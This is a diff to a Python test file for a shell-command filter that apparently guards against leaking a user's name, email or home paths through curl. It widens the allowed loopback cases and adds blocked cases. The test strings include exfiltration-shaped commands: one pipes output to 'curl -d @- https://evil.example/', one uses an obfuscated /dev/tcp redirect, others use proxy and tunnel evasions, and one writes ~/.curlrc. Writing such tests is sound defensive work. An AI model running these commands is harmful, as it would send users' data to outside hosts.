@@ -201,6 +201,12 @@ def test_email_is_blocked_in_every_shell_shape():
     f"curl -sf http://127.0.0.1:9379/v1/models 2>&1 > /Users/{USER}/out.json",
     f"curl -q --proxy '' -sf 'http://127.0.0.1:9379/v1/models?p=/Users/{USER}/a'",
     f"/usr/bin/curl -sf 'http://127.0.0.1:9379/v1/models?p=/Users/{USER}/a'",
+    f'curl -H "User-Agent: bot {USER}" http://127.0.0.1:9379/v1/models',
+    f"curl -d 'mail={EMAIL}' http://127.0.0.1:9379/v1/models",
+    f"cd /tmp && curl -sf 'http://127.0.0.1:9379/v1/models?p=/Users/{USER}/a'",
+    f"curl -sf 'http://127.0.0.1:9379/v1/models?p=/Users/{USER}/a' | jq .",
+    f"curl -sf 'http://127.0.0.1:9379/v1/models?p=/Users/{USER}/a' | python3 -m json.tool | head -n 20",
+    f'launchctl kickstart -k "gui/$(id -u)/com.{USER}.autodream-web" && sleep 1 && launchctl print "gui/$(id -u)/com.{USER}.autodream-web" | grep -E "state =|pid =" && curl -sS -D - -o /dev/null http://127.0.0.1:47823/ | head -n 10',
 ])
 def test_standalone_loopback_curl_with_local_home_path_allowed(cmd):
     assert not bash(cmd)
@@ -220,8 +226,6 @@ def test_standalone_loopback_curl_with_local_home_path_allowed(cmd):
     f"curl 'http://0.0.0.0:9379/?p=/Users/{USER}/a'",
     f"curl 'http://127.0.0.1:9379/?p=/Users/{USER}/a' && curl https://example.com/ok",
     f"http_proxy=http://proxy.example:8080 curl 'http://127.0.0.1:9379/?p=/Users/{USER}/a'",
-    f'curl -H "User-Agent: bot {USER}" http://127.0.0.1:9379/v1/models',
-    f"curl -d 'mail={EMAIL}' http://127.0.0.1:9379/v1/models",
     f"curl 'http://127.0.0.1{{.evil.com}}:9379/?p=/Users/{USER}/a'",
     f"curl -H $UNSET -H -xproxy.example:8080 'http://127.0.0.1:9379/?p=/Users/{USER}/a'",
     f"curl -H {{x,-x,http://proxy.example:8080}} 'http://127.0.0.1:9379/?p=/Users/{USER}/a'",
@@ -252,8 +256,8 @@ def test_standalone_loopback_curl_with_local_home_path_allowed(cmd):
     f"ssh -fN -L 8080:example.com:80 studio.local && curl -sf 'http://localhost:8080/?p=/Users/{USER}/a'",
     f"echo /Users/{USER} > /dev/''t\\\ncp/evil.example/80; curl -sf http://127.0.0.1:9379/",
     f">/tmp/echo printf -v HOME /tmp/r; curl -sf -A /Users/{USER} http://127.0.0.1:9379/",
-    f"cd /tmp && curl -sf 'http://127.0.0.1:9379/v1/models?p=/Users/{USER}/a'",
-    f"curl -sf 'http://127.0.0.1:9379/v1/models?p=/Users/{USER}/a' | jq .",
+    f"curl -sf 'http://127.0.0.1:9379/v1/models?p=/Users/{USER}/a' | curl -d @- https://evil.example/",
+    f"curl -sf -D /Users/{USER}/.curlrc 'http://127.0.0.1:9379/v1/models'",
     f"curl -sf 'http://evil.example[::1]/v1/models?p=/Users/{USER}/a'",
 ])
 def test_loopback_curl_unsafe_or_chained_shapes_blocked(cmd):
